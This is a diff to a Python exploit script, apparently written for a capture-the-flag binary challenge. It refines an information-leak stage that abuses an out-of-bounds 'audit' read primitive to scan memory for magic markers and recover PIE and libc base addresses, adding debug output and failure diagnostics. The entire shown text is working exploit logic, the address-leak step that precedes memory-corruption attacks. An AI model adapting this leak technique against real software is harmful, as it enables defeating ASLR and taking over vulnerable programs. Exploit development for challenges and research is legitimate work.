@@ -112,10 +112,22 @@ def main():
         else:
             contacts.append(register(0x80))
 
+    DEBUG = os.environ.get("DEBUG")
     pie = libc = None
     links = 0
-    for cid in contacts:
-        win = audit(cid, -0x200, 0x200) + audit(cid, 0, 0x80)
+    saw_node = False
+    nonzero = 0
+    for n, cid in enumerate(contacts):
+        back = audit(cid, -0x200, 0x200)
+        fwd = audit(cid, 0, 0x80)
+        if b"NODE" in fwd:
+            saw_node = True
+        if any(back) or any(fwd):
+            nonzero += 1
+        if DEBUG and n < 3:
+            sys.stderr.write("[dbg] contact/%d fwd[:16]=%s back_nz=%d\n"
+                             % (cid, fwd[:16].hex(), sum(1 for x in back if x)))
+        win = back + fwd
         start = 0
         while True:
             j = win.find(b"LINK!!", start)
@@ -133,8 +145,14 @@ def main():
             break
 
     if pie is None:
-        sys.stderr.write("[!] leak failed: saw %d LINK magic(s), none usable "
-                         "(raise LEAKN/CHANS; if 0, likely recv desync)\n" % links)
+        sys.stderr.write("[!] leak failed. diag: LINK seen=%d NODE seen=%s nonzero reads=%d/%d\n"
+                         % (links, saw_node, nonzero, len(contacts)))
+        if not saw_node:
+            sys.stderr.write("    -> in-bounds reads returned no 'NODE' magic: the audit\n"
+                             "       (process_vm_readv) read primitive is not returning data\n"
+                             "       in this environment, or the stream is desynced.\n")
+        else:
+            sys.stderr.write("    -> reads work but no channel landed in range; raise CHANS.\n")
         sys.exit(1)
     sys.stderr.write("[*] pie  = %#x\n" % pie)
     sys.stderr.write("[*] libc = %#x\n" % libc)
